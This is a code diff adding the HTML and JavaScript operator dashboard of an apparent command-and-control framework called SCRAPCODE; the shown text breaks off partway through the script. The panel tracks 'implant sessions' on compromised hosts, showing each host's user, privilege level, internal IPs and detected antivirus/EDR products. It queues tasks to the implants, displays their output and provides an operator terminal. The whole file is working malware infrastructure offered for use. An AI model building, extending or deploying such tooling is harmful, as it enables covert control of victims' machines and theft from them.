@@ -1,0 +1,1678 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SCRAPCODE C2</title>
+<style>
+:root {
+    --bg-deepest: #060a13;
+    --bg-dark: #0b1120;
+    --bg-panel: #111827;
+    --bg-card: #1a2332;
+    --bg-card-hover: #1e293b;
+    --bg-input: #0f1729;
+    --border: #1e293b;
+    --border-focus: #10b981;
+    --text-primary: #e2e8f0;
+    --text-secondary: #94a3b8;
+    --text-dim: #64748b;
+    --green: #10b981;
+    --green-dim: #065f46;
+    --red: #ef4444;
+    --red-dim: #7f1d1d;
+    --yellow: #f59e0b;
+    --yellow-dim: #78350f;
+    --cyan: #22d3ee;
+    --purple: #a78bfa;
+    --font-mono: 'Cascadia Code', 'Fira Code', 'JetBrains Mono', 'Consolas', 'Monaco', monospace;
+}
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body {
+    font-family: var(--font-mono);
+    background: var(--bg-deepest);
+    color: var(--text-primary);
+    height: 100vh;
+    overflow: hidden;
+    display: flex;
+    flex-direction: column;
+}
+/* ── Header ──────────────────────────────────────── */
+header {
+    background: var(--bg-dark);
+    border-bottom: 1px solid var(--border);
+    padding: 0 20px;
+    height: 52px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-shrink: 0;
+}
+.logo {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+}
+.logo-icon {
+    color: var(--red);
+    font-size: 20px;
+    font-weight: 900;
+    letter-spacing: 3px;
+}
+.logo-sub {
+    color: var(--text-dim);
+    font-size: 11px;
+}
+.logo-svg {
+    width: 38px;
+    height: 38px;
+    flex-shrink: 0;
+    filter: drop-shadow(0 0 6px rgba(204, 0, 0, 0.3));
+}
+.logo-text {
+    display: flex;
+    flex-direction: column;
+    gap: 1px;
+}
+.logo-svg .eye-glow {
+    animation: eyePulse 3s ease-in-out infinite;
+}
+@keyframes eyePulse {
+    0%, 100% { opacity: 0.9; }
+    50% { opacity: 0.3; }
+}
+.header-stats {
+    display: flex;
+    align-items: center;
+    gap: 20px;
+    font-size: 12px;
+    color: var(--text-secondary);
+}
+.stat-badge {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    padding: 4px 10px;
+    background: var(--bg-card);
+    border-radius: 4px;
+    border: 1px solid var(--border);
+}
+.stat-badge .dot {
+    width: 8px;
+    height: 8px;
+    border-radius: 50%;
+    background: var(--green);
+    animation: pulse 2s ease-in-out infinite;
+}
+@keyframes pulse {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.4; }
+}
+/* ── Layout ──────────────────────────────────────── */
+.container {
+    display: flex;
+    flex: 1;
+    overflow: hidden;
+}
+/* ── Sidebar ─────────────────────────────────────── */
+.sidebar {
+    width: 300px;
+    min-width: 300px;
+    background: var(--bg-dark);
+    border-right: 1px solid var(--border);
+    display: flex;
+    flex-direction: column;
+    overflow: hidden;
+}
+.sidebar-header {
+    padding: 14px 16px 10px;
+    border-bottom: 1px solid var(--border);
+}
+.sidebar-header h2 {
+    font-size: 11px;
+    text-transform: uppercase;
+    letter-spacing: 2px;
+    color: var(--text-dim);
+    margin-bottom: 10px;
+}
+.search-input {
+    width: 100%;
+    padding: 7px 10px;
+    background: var(--bg-input);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    color: var(--text-primary);
+    font-family: var(--font-mono);
+    font-size: 12px;
+    outline: none;
+    transition: border-color 0.2s;
+}
+.search-input:focus { border-color: var(--border-focus); }
+.search-input::placeholder { color: var(--text-dim); }
+.session-list {
+    flex: 1;
+    overflow-y: auto;
+    padding: 8px;
+}
+.session-list::-webkit-scrollbar { width: 6px; }
+.session-list::-webkit-scrollbar-track { background: transparent; }
+.session-list::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+.session-card {
+    padding: 10px 12px;
+    margin-bottom: 4px;
+    border-radius: 6px;
+    border: 1px solid transparent;
+    cursor: pointer;
+    transition: all 0.15s ease;
+}
+.session-card:hover {
+    background: var(--bg-card-hover);
+    border-color: var(--border);
+}
+.session-card.active {
+    background: var(--bg-card);
+    border-color: var(--green);
+    box-shadow: 0 0 10px rgba(16, 185, 129, 0.08);
+}
+.session-card .top-row {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 3px;
+}
+.session-card .hostname {
+    font-size: 13px;
+    font-weight: 600;
+    color: var(--text-primary);
+    display: flex;
+    align-items: center;
+    gap: 6px;
+}
+.session-card .hostname .alive-dot {
+    width: 7px;
+    height: 7px;
+    border-radius: 50%;
+    flex-shrink: 0;
+}
+.session-card .hostname .alive-dot.alive { background: var(--green); animation: pulse 2s ease-in-out infinite; }
+.session-card .hostname .alive-dot.stale { background: var(--yellow); }
+.session-card .hostname .alive-dot.dead { background: var(--red); }
+.session-card .user {
+    font-size: 11px;
+    color: var(--text-secondary);
+    margin-bottom: 3px;
+    padding-left: 13px;
+}
+.session-card .meta {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    padding-left: 13px;
+}
+.integrity-badge {
+    font-size: 10px;
+    font-weight: 600;
+    padding: 1px 6px;
+    border-radius: 3px;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+}
+.integrity-badge.high, .integrity-badge.system {
+    background: var(--red-dim);
+    color: var(--red);
+}
+.integrity-badge.medium {
+    background: var(--yellow-dim);
+    color: var(--yellow);
+}
+.integrity-badge.low, .integrity-badge.unknown {
+    background: rgba(100, 116, 139, 0.2);
+    color: var(--text-dim);
+}
+.last-seen {
+    font-size: 10px;
+    color: var(--text-dim);
+}
+/* ── Main Panel ──────────────────────────────────── */
+.main-panel {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    overflow: hidden;
+}
+.no-session {
+    flex: 1;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-direction: column;
+    gap: 16px;
+    color: var(--text-dim);
+}
+.no-session .big-icon {
+    font-size: 48px;
+    opacity: 0.3;
+}
+.no-session p { font-size: 14px; }
+.session-view {
+    display: none;
+    flex-direction: column;
+    flex: 1;
+    overflow: hidden;
+}
+.session-view.visible {
+    display: flex;
+}
+/* ── Session Detail Card ─────────────────────────── */
+.detail-card {
+    background: var(--bg-panel);
+    border-bottom: 1px solid var(--border);
+    padding: 16px 20px;
+    flex-shrink: 0;
+}
+.detail-card .detail-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 12px;
+}
+.detail-card .session-id {
+    font-size: 14px;
+    font-weight: 700;
+    color: var(--cyan);
+}
+.detail-card .detail-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+    gap: 6px 24px;
+}
+.detail-item {
+    display: flex;
+    gap: 8px;
+    font-size: 12px;
+}
+.detail-item .label {
+    color: var(--text-dim);
+    min-width: 70px;
+}
+.detail-item .value {
+    color: var(--text-primary);
+    word-break: break-all;
+}
+/* ── Results ─────────────────────────────────────── */
+.results-area {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    overflow: hidden;
+    background: var(--bg-deepest);
+}
+.results-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 10px 20px;
+    background: var(--bg-panel);
+    border-bottom: 1px solid var(--border);
+    flex-shrink: 0;
+}
+.results-header h3 {
+    font-size: 11px;
+    text-transform: uppercase;
+    letter-spacing: 2px;
+    color: var(--text-dim);
+}
+.results-header .results-actions {
+    display: flex;
+    gap: 8px;
+}
+.results-header .small-btn {
+    padding: 3px 8px;
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    border-radius: 3px;
+    color: var(--text-secondary);
+    font-family: var(--font-mono);
+    font-size: 10px;
+    cursor: pointer;
+    transition: all 0.15s;
+}
+.results-header .small-btn:hover { border-color: var(--green); color: var(--green); }
+.results-output {
+    flex: 1;
+    overflow-y: auto;
+    padding: 12px 20px;
+    font-size: 12px;
+    line-height: 1.6;
+}
+.results-output::-webkit-scrollbar { width: 6px; }
+.results-output::-webkit-scrollbar-track { background: transparent; }
+.results-output::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+.result-block {
+    margin-bottom: 16px;
+    border-left: 2px solid var(--border);
+    padding-left: 12px;
+}
+.result-block.success { border-left-color: var(--green); }
+.result-block.failure { border-left-color: var(--red); }
+.result-header {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    margin-bottom: 4px;
+    font-size: 11px;
+}
+.result-header .task-id { color: var(--cyan); }
+.result-header .timestamp { color: var(--text-dim); font-size: 10px; }
+.result-header .status-ok { color: var(--green); font-weight: 700; }
+.result-header .status-fail { color: var(--red); font-weight: 700; }
+#results-title { display: flex; align-items: center; gap: 10px; }
+#results-title .session-tag {
+    font-size: 10px;
+    font-weight: 400;
+    padding: 2px 8px;
+    background: rgba(16, 185, 129, 0.1);
+    border: 1px solid var(--green-dim);
+    border-radius: 3px;
+    color: var(--green);
+}
+.result-body {
+    white-space: pre-wrap;
+    word-break: break-all;
+    color: var(--text-secondary);
+    font-size: 12px;
+}
+.no-results {
+    color: var(--text-dim);
+    text-align: center;
+    padding: 40px;
+    font-size: 13px;
+}
+/* ── Toasts ──────────────────────────────────────── */
+.toast-container {
+    position: fixed;
+    bottom: 20px;
+    right: 20px;
+    display: flex;
+    flex-direction: column-reverse;
+    gap: 8px;
+    z-index: 1000;
+    pointer-events: none;
+}
+.toast {
+    padding: 8px 14px;
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 12px;
+    color: var(--text-primary);
+    animation: toastIn 0.3s ease, toastOut 0.3s ease 2.7s forwards;
+    pointer-events: auto;
+    max-width: 360px;
+}
+.toast.success { border-color: var(--green-dim); }
+.toast.error { border-color: var(--red-dim); }
+@keyframes toastIn {
+    from { opacity: 0; transform: translateY(10px); }
+    to { opacity: 1; transform: translateY(0); }
+}
+@keyframes toastOut {
+    from { opacity: 1; }
+    to { opacity: 0; }
+}
+/* ── Empty state ─────────────────────────────────── */
+.empty-sessions {
+    padding: 30px 16px;
+    text-align: center;
+    color: var(--text-dim);
+    font-size: 12px;
+    line-height: 1.8;
+}
+/* ── CLI Terminal ───────────────────────────────── */
+.terminal-wrapper {
+    flex-shrink: 0;
+    display: flex;
+    flex-direction: column;
+    border-top: 2px solid #8b0000;
+    background: #0a0808;
+    transition: height 0.2s ease;
+    overflow: hidden;
+}
+.terminal-wrapper.collapsed .terminal-body {
+    display: none;
+}
+.terminal-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 0 16px;
+    height: 30px;
+    min-height: 30px;
+    background: linear-gradient(180deg, #1a0a0a 0%, #120808 100%);
+    border-bottom: 1px solid #2a1515;
+    cursor: pointer;
+    user-select: none;
+    flex-shrink: 0;
+}
+.terminal-header .terminal-title {
+    font-size: 10px;
+    text-transform: uppercase;
+    letter-spacing: 2px;
+    color: #8b0000;
+    font-weight: 700;
+}
+.terminal-header .terminal-session {
+    font-size: 11px;
+    color: #cc4444;
+    flex: 1;
+    text-align: center;
+}
+.terminal-header .terminal-toggle {
+    font-size: 11px;
+    color: #555;
+    cursor: pointer;
+    background: none;
+    border: none;
+    font-family: var(--font-mono);
+    padding: 2px 8px;
+}
+.terminal-header .terminal-toggle:hover {
+    color: #cc4444;
+}
+.terminal-body {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    overflow: hidden;
+    min-height: 0;
+}
+.terminal-output {
+    flex: 1;
+    overflow-y: auto;
+    padding: 8px 14px;
+    font-size: 12px;
+    line-height: 1.5;
+    color: #999;
+    min-height: 0;
+}
+.terminal-output::-webkit-scrollbar { width: 5px; }
+.terminal-output::-webkit-scrollbar-track { background: transparent; }
+.terminal-output::-webkit-scrollbar-thumb { background: #2a1515; border-radius: 3px; }
+.term-line { margin-bottom: 1px; white-space: pre-wrap; word-break: break-all; }
+.term-prompt { color: #8b0000; font-weight: 700; }
+.term-cmd { color: #e0e0e0; }
+.term-output { color: #999; }
+.term-error { color: #cc4444; }
+.term-success { color: #10b981; }
+.term-info { color: #555; }
+.term-header { color: #8b0000; font-weight: 700; }
+.term-table-header { color: #7777bb; }
+.term-highlight { color: #22d3ee; }
+.terminal-input-row {
+    display: flex;
+    align-items: center;
+    padding: 6px 14px;
+    border-top: 1px solid #1a0e0e;
+    background: #080505;
+    flex-shrink: 0;
+}
+.terminal-input-row .prompt-text {
+    color: #8b0000;
+    font-size: 12px;
+    font-weight: 700;
+    white-space: nowrap;
+    margin-right: 8px;
+}
+.terminal-input-row input {
+    flex: 1;
+    background: transparent;
+    border: none;
+    color: #e0e0e0;
+    font-family: var(--font-mono);
+    font-size: 12px;
+    outline: none;
+    caret-color: #cc4444;
+}
+.terminal-input-row input::placeholder {
+    color: #2a2020;
+}
+</style>
+</head>
+<body>
+
+<header>
+    <div class="logo">
+        <svg class="logo-svg" viewBox="0 0 200 200" xmlns="http://www.w3.org/2000/svg">
+        <defs>
+        <linearGradient id="gMt" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#999"/><stop offset="100%" stop-color="#444"/></linearGradient>
+        <linearGradient id="gBn" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#d4c8b0"/><stop offset="100%" stop-color="#9e8e70"/></linearGradient>
+        <radialGradient id="gEy"><stop offset="0%" stop-color="#ff4444"/><stop offset="100%" stop-color="#880000"/></radialGradient>
+        </defs>
+        <!-- Gear ring -->
+        <circle cx="100" cy="100" r="90" fill="none" stroke="url(#gMt)" stroke-width="10"/>
+        <!-- Gear teeth (20) -->
+        <g fill="#777" transform="translate(100,100)"><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(0)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(18)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(36)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(54)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(72)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(90)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(108)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(126)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(144)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(162)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(180)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(198)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(216)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(234)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(252)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(270)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(288)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(306)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(324)"/><rect x="-4.5" y="-99" width="9" height="14" rx="1" transform="rotate(342)"/></g>
+        <!-- Inner dark fill -->
+        <circle cx="100" cy="100" r="84" fill="#0a0a0a"/>
+        <!-- 8-pointed Chaos Star arrows -->
+        <g fill="#8b1a1a" stroke="#550000" stroke-width="0.5" transform="translate(100,100)"><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(0)"/><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(45)"/><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(90)"/><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(135)"/><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(180)"/><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(225)"/><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(270)"/><polygon points="0,-81 -10,-38 0,-33 10,-38" transform="rotate(315)"/></g>
+        <!-- Center disc -->
+        <circle cx="100" cy="100" r="33" fill="#111" stroke="#555" stroke-width="1.5"/>
+        <!-- Skull cranium -->
+        <path d="M81,102 C81,78 89,69 100,67 C111,69 119,78 119,102Z" fill="url(#gBn)" stroke="#7a6a50" stroke-width="0.5"/>
+        <!-- Eye sockets -->
+        <ellipse cx="91" cy="89" rx="7" ry="6" fill="#080808"/><ellipse cx="109" cy="89" rx="7" ry="6" fill="#080808"/>
+        <!-- Eye glow -->
+        <ellipse class="eye-glow" cx="91" cy="89" rx="4" ry="3.5" fill="url(#gEy)"/><ellipse class="eye-glow" cx="109" cy="89" rx="4" ry="3.5" fill="url(#gEy)"/>
+        <!-- Inner eye highlights -->
+        <ellipse cx="91" cy="88" rx="1.8" ry="1.3" fill="#ff6666" opacity="0.5"/><ellipse cx="109" cy="88" rx="1.8" ry="1.3" fill="#ff6666" opacity="0.5"/>
+        <!-- Nasal cavity -->
+        <path d="M97,97 L100,103 L103,97Z" fill="#1a1208"/>
+        <!-- Jaw -->
+        <path d="M83,102 L83,112 Q85,119 100,121 Q115,119 117,112 L117,102Z" fill="url(#gBn)" stroke="#7a6a50" stroke-width="0.5"/>
+        <!-- Teeth -->
+        <line x1="83" y1="106" x2="117" y2="106" stroke="#1a1208" stroke-width="1"/>
+        <line x1="89" y1="106" x2="89" y2="113" stroke="#1a1208" stroke-width="0.8"/><line x1="93" y1="106" x2="93" y2="115" stroke="#1a1208" stroke-width="0.8"/><line x1="97" y1="106" x2="97" y2="117" stroke="#1a1208" stroke-width="0.8"/><line x1="100" y1="106" x2="100" y2="117.5" stroke="#1a1208" stroke-width="0.8"/><line x1="103" y1="106" x2="103" y2="117" stroke="#1a1208" stroke-width="0.8"/><line x1="107" y1="106" x2="107" y2="115" stroke="#1a1208" stroke-width="0.8"/><line x1="111" y1="106" x2="111" y2="113" stroke="#1a1208" stroke-width="0.8"/>
+        <!-- Mechanical augmentation (right half) -->
+        <line x1="113" y1="74" x2="119" y2="74" stroke="#666" stroke-width="1"/><line x1="119" y1="74" x2="119" y2="82" stroke="#666" stroke-width="1"/><circle cx="119" cy="82" r="1.5" fill="#cc0000" opacity="0.5"/>
+        <line x1="114" y1="112" x2="120" y2="112" stroke="#666" stroke-width="0.8"/><circle cx="120" cy="112" r="1" fill="#666"/>
+        </svg>
+        <div class="logo-text">
+            <span class="logo-icon">SCRAPCODE</span>
+            <span class="logo-sub">C2 Dashboard</span>
+        </div>
+    </div>
+    <div class="header-stats">
+        <div class="stat-badge">
+            <span class="dot"></span>
+            <span id="session-count">0 sessions</span>
+        </div>
+    </div>
+</header>
+
+<div class="container">
+    <!-- Sidebar -->
+    <aside class="sidebar">
+        <div class="sidebar-header">
+            <h2>Implant Sessions</h2>
+            <input type="text" class="search-input" id="session-search"
+                   placeholder="Filter sessions..." oninput="filterSessions()">
+        </div>
+        <div class="session-list" id="session-list"></div>
+    </aside>
+
+    <!-- Main Panel -->
+    <div class="main-panel">
+        <!-- No session selected -->
+        <div class="no-session" id="no-session">
+            <div class="big-icon">&gt;_</div>
+            <p>Select a session to begin</p>
+        </div>
+
+        <!-- Session view -->
+        <div class="session-view" id="session-view">
+            <!-- Detail card -->
+            <div class="detail-card">
+                <div class="detail-header">
+                    <span class="session-id" id="detail-id"></span>
+                </div>
+                <div class="detail-grid" id="detail-grid"></div>
+            </div>
+
+            <!-- Results -->
+            <div class="results-area">
+                <div class="results-header">
+                    <h3 id="results-title">Task Results</h3>
+                    <div class="results-actions">
+                        <button class="small-btn" onclick="toggleAutoScroll()" id="autoscroll-btn">Auto-scroll: ON</button>
+                        <button class="small-btn" onclick="clearResultsView()">Clear View</button>
+                    </div>
+                </div>
+                <div class="results-output" id="results-output"></div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- CLI Terminal -->
+<div class="terminal-wrapper" id="terminal-wrapper" style="height: 300px;">
+    <div class="terminal-header" onclick="window._toggleTerminal()">
+        <span class="terminal-title">// terminal</span>
+        <span class="terminal-session" id="terminal-session-label">no session</span>
+        <button class="terminal-toggle" id="terminal-toggle-btn" onclick="event.stopPropagation(); window._toggleTerminal()">[ - ]</button>
+    </div>
+    <div class="terminal-body" id="terminal-body">
+        <div class="terminal-output" id="terminal-output"></div>
+        <div class="terminal-input-row">
+            <span class="prompt-text" id="terminal-prompt">scrapcode&gt;</span>
+            <input type="text" id="terminal-input" placeholder="Type 'help' for commands..."
+                   autocomplete="off" spellcheck="false">
+        </div>
+    </div>
+</div>
+
+<!-- Toast container -->
+<div class="toast-container" id="toast-container"></div>
+
+<script>
+(function() {
+    'use strict';
+
+    const API = window.location.origin;
+    let sessions = [];
+    let selectedId = null;
+    let autoScroll = true;
+    let searchFilter = '';
+    let lastResultCount = 0;
+
+    // ── Fetching ────────────────────────────────────────
+
+    async function fetchSessions() {
+        try {
+            const resp = await fetch(API + '/admin/sessions');
+            if (!resp.ok) return;
+            sessions = await resp.json();
+            renderSessions();
+            updateHeaderStats();
+        } catch (e) {
+            // Network error - server might be restarting
+        }
+    }
+
+    async function fetchResults() {
+        if (!selectedId) return;
+        try {
+            const resp = await fetch(API + '/admin/results/' + selectedId);
+            if (!resp.ok) {
+                if (resp.status === 404) {
+                    toast('Session not found', 'error');
+                    deselectSession();
+                }
+                return;
+            }
+            const results = await resp.json();
+            renderResults(results);
+        } catch (e) {
+            // Network error
+        }
+    }
+
+    async function queueTask(op, params) {
+        if (!selectedId) {
+            toast('No session selected', 'error');
+            return;
+        }
+        const body = Object.assign({ op: op }, params || {});
+        try {
+            const resp = await fetch(API + '/admin/task/' + selectedId, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(body)
+            });
+            if (resp.ok) {
+                const data = await resp.json();
+                toast('Queued: ' + op + ' [' + data.short_id + ']', 'success');
+            } else if (resp.status === 404) {
+                toast('Session not found', 'error');
+            } else if (resp.status === 422) {
+                toast('Invalid task parameters', 'error');
+            } else {
+                toast('Error queuing task: HTTP ' + resp.status, 'error');
+            }
+        } catch (e) {
+            toast('Network error', 'error');
+        }
+    }
+
+    // ── Rendering ───────────────────────────────────────
+
+    function updateHeaderStats() {
+        var alive = 0;
+        for (var i = 0; i < sessions.length; i++) {
+            if (sessions[i].last_seen_secs < sessions[i].sleep_interval * 3) alive++;
+        }
+        document.getElementById('session-count').textContent =
+            sessions.length + ' session' + (sessions.length !== 1 ? 's' : '') +
+            ' (' + alive + ' alive)';
+    }
+
+    function renderSessions() {
+        var list = document.getElementById('session-list');
+        var filtered = sessions;
+        if (searchFilter) {
+            var q = searchFilter.toLowerCase();
+            filtered = sessions.filter(function(s) {
+                return s.hostname.toLowerCase().indexOf(q) !== -1 ||
+                       s.username.toLowerCase().indexOf(q) !== -1 ||
+                       s.domain.toLowerCase().indexOf(q) !== -1 ||
+                       s.short_id.toLowerCase().indexOf(q) !== -1;
+            });
+        }
+
+        if (filtered.length === 0) {
+            list.innerHTML = '<div class="empty-sessions">' +
+                (sessions.length === 0 ? 'Waiting for implant callbacks...' : 'No sessions match filter') +
+                '</div>';
+            return;
+        }
+
+        // Sort: alive first, then by last_seen
+        filtered.sort(function(a, b) { return a.last_seen_secs - b.last_seen_secs; });
+
+        var html = '';
+        for (var i = 0; i < filtered.length; i++) {
+            var s = filtered[i];
+            var aliveClass = getAliveClass(s);
+            var intClass = s.integrity.toLowerCase();
+            if (intClass !== 'high' && intClass !== 'medium' && intClass !== 'low' && intClass !== 'system') {
+                intClass = 'unknown';
+            }
+            var isActive = s.id === selectedId;
+            html += '<div class="session-card' + (isActive ? ' active' : '') + '" onclick="window._selectSession(\'' + s.id + '\')">' +
+                '<div class="top-row">' +
+                    '<span class="hostname"><span class="alive-dot ' + aliveClass + '"></span>' + esc(s.hostname) + '</span>' +
+                '</div>' +
+                '<div class="user">' + esc(s.domain ? s.domain + '\\' + s.username : s.username) + '</div>' +
+                '<div class="meta">' +
+                    '<span class="integrity-badge ' + intClass + '">' + esc(s.integrity) + '</span>' +
+                    '<span class="last-seen">' + formatAge(s.last_seen_secs) + '</span>' +
+                    (s.pending_tasks > 0 ? '<span style="color:var(--yellow);font-size:10px">' + s.pending_tasks + ' pending</span>' : '') +
+                '</div>' +
+            '</div>';
+        }
+        list.innerHTML = html;
+    }
+
+    function renderDetails(s) {
+        document.getElementById('detail-id').textContent = s.short_id + ' - ' + s.hostname;
+
+        var grid = document.getElementById('detail-grid');
+        var items = [
+            ['Host', s.hostname],
+            ['User', (s.domain ? s.domain + '\\' : '') + s.username],
+            ['OS', s.os_version],
+            ['Arch', s.arch],
+            ['Integrity', s.integrity],
+            ['PID', s.pid + ' (' + s.process_name + ')'],
+            ['IPs', s.internal_ips.join(', ') || 'n/a'],
+            ['AV/EDR', s.av_edr.length > 0 ? s.av_edr.join(', ') : 'none detected'],
+            ['Sleep', s.sleep_interval + 's ±' + Math.round(s.jitter * 100) + '%'],
+            ['First Seen', s.first_seen || 'n/a'],
+            ['Last Seen', formatAge(s.last_seen_secs)],
+        ];
+
+        var html = '';
+        for (var i = 0; i < items.length; i++) {
+            html += '<div class="detail-item">' +
+                '<span class="label">' + items[i][0] + '</span>' +
+                '<span class="value">' + esc(String(items[i][1])) + '</span>' +
+            '</div>';
+        }
+        grid.innerHTML = html;
+    }
+
+    function renderResults(results) {
+        var container = document.getElementById('results-output');
+        if (!results || results.length === 0) {
+            container.innerHTML = '<div class="no-results">No results yet. Queue a task to get started.</div>';
+            lastResultCount = 0;
+            return;
+        }
+
+        var html = '';
+        for (var i = 0; i < results.length; i++) {
+            var r = results[i];
+            var cls = r.success ? 'success' : 'failure';
+            var statusCls = r.success ? 'status-ok' : 'status-fail';
+            var statusTxt = r.success ? 'OK' : 'FAIL';
+            html += '<div class="result-block ' + cls + '">' +
+                '<div class="result-header">' +
+                    '<span class="task-id">' + esc(r.short_id) + '</span>' +
+                    '<span class="' + statusCls + '">[' + statusTxt + ']</span>' +
+                    (r.received_at ? '<span class="timestamp">' + esc(r.received_at) + '</span>' : '') +
+                '</div>' +
+                '<div class="result-body">' + esc(r.output) + '</div>' +
+            '</div>';
+        }
+        container.innerHTML = html;
+
+        // Auto-scroll if new results appeared
+        if (autoScroll && results.length > lastResultCount) {
+            container.scrollTop = container.scrollHeight;
+        }
+        lastResultCount = results.length;
+    }
+
+    // ── Actions ─────────────────────────────────────────
+
+    window._selectSession = function(id) {
+        var previousId = selectedId;
+        selectedId = id;
+        lastResultCount = 0;
+        document.getElementById('no-session').style.display = 'none';
+        document.getElementById('session-view').classList.add('visible');
+
+        // Clear results panel when switching sessions
+        if (previousId !== id) {
+            document.getElementById('results-output').innerHTML =
+                '<div class="no-results">Loading results...</div>';
+        }
+
+        // Find session data and render details + results header
+        for (var i = 0; i < sessions.length; i++) {
+            if (sessions[i].id === id) {
+                renderDetails(sessions[i]);
+                updateResultsTitle(sessions[i]);
+                break;
+            }
+        }
+
+        // Highlight in sidebar
+        renderSessions();
+
+        // Fetch results immediately
+        fetchResults();
+        termUpdatePrompt();
+    };
+
+    function deselectSession() {
+        selectedId = null;
+        lastResultCount = 0;
+        document.getElementById('no-session').style.display = '';
+        document.getElementById('session-view').classList.remove('visible');
+        document.getElementById('results-title').innerHTML = 'Task Results';
+        renderSessions();
+        termUpdatePrompt();
+    }
+
+    function updateResultsTitle(s) {
+        var title = document.getElementById('results-title');
+        title.innerHTML = 'Task Results <span class="session-tag">' +
+            esc(s.short_id) + ' @ ' + esc(s.hostname) + '</span>';
+    }
+
+    window.clearResultsView = function() {
+        document.getElementById('results-output').innerHTML =
+            '<div class="no-results">View cleared. Results still exist server-side.</div>';
+        lastResultCount = 0;
+    };
+
+    window.toggleAutoScroll = function() {
+        autoScroll = !autoScroll;
+        document.getElementById('autoscroll-btn').textContent =
+            'Auto-scroll: ' + (autoScroll ? 'ON' : 'OFF');
+    };
+
+    window.filterSessions = function() {
+        searchFilter = document.getElementById('session-search').value;
+        renderSessions();
+    };
+
+    // ── Helpers ─────────────────────────────────────────
+
+    function getAliveClass(s) {
+        var threshold = s.sleep_interval || 10;
+        if (s.last_seen_secs < threshold * 3) return 'alive';
+        if (s.last_seen_secs < threshold * 10) return 'stale';
+        return 'dead';
+    }
+
+    function formatAge(secs) {
+        if (secs < 60) return secs + 's ago';
+        if (secs < 3600) return Math.floor(secs / 60) + 'm ago';
+        if (secs < 86400) return Math.floor(secs / 3600) + 'h ago';
+        return Math.floor(secs / 86400) + 'd ago';
+    }
+
+    function esc(str) {
+        if (!str) return '';
+        return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+    }
+
+    function toast(msg, type) {
+        var container = document.getElementById('toast-container');
+        var el = document.createElement('div');
+        el.className = 'toast ' + (type || '');
+        el.textContent = msg;
+        container.appendChild(el);
+        setTimeout(function() {
+            if (el.parentNode) el.parentNode.removeChild(el);
+        }, 3000);
+    }
+
+    // ── CLI Terminal ────────────────────────────────────
+
+    let termHistory = [];
+    let termHistoryIdx = -1;
+    let termWaitingTaskId = null;
+    let termPollInterval = null;
+    let termCollapsed = false;
+    let tabCompletions = [];
+    let tabIndex = -1;
+    let tabPrefix = '';
+
+    function termInit() {
+        var input = document.getElementById('terminal-input');
+        input.addEventListener('keydown', termHandleKey);
+
+        document.getElementById('terminal-body').addEventListener('click', function(e) {
+            if (e.target.tagName !== 'INPUT') {
+                document.getElementById('terminal-input').focus();
+            }
+        });
+
+        document.addEventListener('keydown', function(e) {
+            if (e.key === '`' && e.ctrlKey) {
+                e.preventDefault();
+                window._toggleTerminal();
+            }
+        });
+
+        termPrintHtml('<span class="term-header">============================================</span>');
